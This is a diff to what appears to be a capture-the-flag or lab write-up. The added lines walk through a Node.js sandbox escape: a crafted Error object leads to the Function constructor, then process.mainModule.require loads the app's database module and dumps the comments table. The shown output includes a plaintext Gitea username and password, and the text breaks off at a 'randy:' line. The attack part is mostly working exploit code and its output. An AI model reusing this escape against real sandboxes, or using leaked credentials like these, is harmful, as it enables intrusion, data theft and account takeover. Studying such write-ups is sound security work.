@@ -253,5 +253,35 @@ await promise.catch(async (e) => {
 [{"table_name":"users"},{"table_name":"tasks"},{"table_name":"comments"},{"table_name":"automations"},{"table_name":"pages"},{"table_name":"images"}]
 ```
 
-These are the table names
+These are the table names, ill start with `comments`
+
+```javascript
+const error = new Error()
+error.name = Symbol()
+const f = async () => error.stack
+const promise = f()
+ 
+await promise.catch(async (e) => {
+  const Error = e.constructor
+  const Function = Error.constructor
+ 
+  const getPool = new Function("return process.mainModule.require('/app/src/db.js')")
+ 
+  const pool = getPool()
+  const result = await pool.query("SELECT * FROM comments")
+ 
+  log(JSON.stringify(result.rows)) // make output a little nicer
+})
+```
+
+```python
+✓ Success
+
+--- Logs ---
+[{"id":1,"task_id":4,"user_id":1,"content":"Randy confirmed he can start next week. Need to get his access sorted before Monday.","created_at":"2026-03-24T19:06:44.132Z"},{"id":2,"task_id":4,"user_id":1,"content":"Created the account on gitea.taskflow.hsm:\n\nUsername: randy\nPassword: R4ndyFr33worK!2025\n\nHe should change this on first login but knowing Randy he probably won't.","created_at":"2026-03-24T19:06:44.147Z"},{"id":3,"task_id":4,"user_id":1,"content":"SSH key upload is enabled so he can push via git+ssh once he adds his public key.","created_at":"2026-03-24T19:06:44.151Z"},{"id":4,"task_id":4,"user_id":1,"content":"Done. Sent Randy the credentials via encrypted email.","created_at":"2026-03-24T19:06:44.156Z"},{"id":5,"task_id":1,"user_id":1,"content":"Pipeline is green. E2E tests run on every push to main. Deploys automatically if tests pass.","created_at":"2026-03-24T19:06:44.164Z"},{"id":6,"task_id":11,"user_id":7,"content":"I feel so many things at the same time","create
+```
+
+```python
+randy:
+```
 
